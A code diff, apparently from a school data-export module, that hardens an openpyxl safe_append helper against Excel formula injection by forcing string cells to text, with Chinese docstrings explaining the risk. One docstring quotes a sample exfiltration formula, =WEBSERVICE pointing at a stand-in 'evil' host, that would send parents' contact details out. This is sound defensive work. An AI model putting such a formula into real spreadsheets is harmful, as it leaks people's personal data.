@@ -196,33 +196,28 @@ def db_today(db: Session) -> date:
 # 那是拿一个用户可见的功能回归去换一个数字本来就不存在的风险（数字不可能是公式）。
 
 
-def safe_cell(ws, row_idx: int, col_idx: int, value) -> None:
-    """写入单个单元格，字符串一律以文本形式落盘（防 Excel 公式注入）。
-
-    Args:
-        ws: openpyxl 的 worksheet。
-        row_idx: 1 起始的行号。
-        col_idx: 1 起始的列号。
-        value: 单元格取值；``None`` 与数字保持 openpyxl 的默认类型推断。
-    """
-    cell = ws.cell(row=row_idx, column=col_idx, value=value)
-    if isinstance(value, str):
-        # 空串也走这里：统一成 inlineStr，避免下游出现混合类型
-        cell.data_type = "s"
-
-
 def safe_append(ws, values) -> None:
-    """追加一行，并对其中字符串单元格套用 :func:`safe_cell` 的同一条防护。
+    """追加一行，并把其中字符串单元格强制以文本落盘（防 Excel 公式注入）。
 
-    比逐个 ``safe_cell(ws, i, j, v)`` 好用：调用点继续用 ``ws.append([...])`` 的
-    直观写法，行号由 ``ws.max_row`` 自动取，不会因为手工数列而错位。
+    openpyxl 会把首字符是 `=` 的字符串**自动置为公式**（`data_type == "f"`，XML 里出现
+    `<f>`），教师打开导出文件即触发 `=WEBSERVICE("http://evil/?"&...)` 把家长联系方式外带。
+    这里在写完之后把字符串单元格的 `data_type` 强制成 `"s"`（`t="inlineStr"`，不产生 `<f>`）；
+    数字/日期保持 openpyxl 推断出的类型 —— 把 85 分也写成 inlineStr 会让 Excel 里整列成绩
+    变文本、`=SUM()` 直接失效，那是拿一个用户可见的功能回归去换数字本不存在的风险。
+
+    🔴 `values` 必须先归一成 `list`：``ws.append`` 与紧随其后的 ``enumerate`` 用的是
+    **同一个序列**，若把生成器 / ``map`` / ``zip`` 结果直接传进来，``append`` 会先把它耗尽，
+    ``enumerate`` 只能拿到空序列 —— 防护**静默失效**（无异常、无日志，导出的 xlsx 里
+    仍会出现 `<f>`）。当前调用点都传 list，但这条守卫的成本只是一次浅拷贝。
 
     Args:
         ws: openpyxl 的 worksheet。
-        values: 该行的单元格取值序列（顺序即列顺序）。
+        values: 该行的单元格取值序列（顺序即列顺序）；迭代器会先被实体化。
     """
-    ws.append(list(values))
+    values = list(values)
+    ws.append(values)
     row_idx = ws.max_row
     for col_idx, value in enumerate(values, 1):
         if isinstance(value, str):
+            # 空串也走这里：统一成 inlineStr，避免下游出现混合类型
             ws.cell(row=row_idx, column=col_idx).data_type = "s"
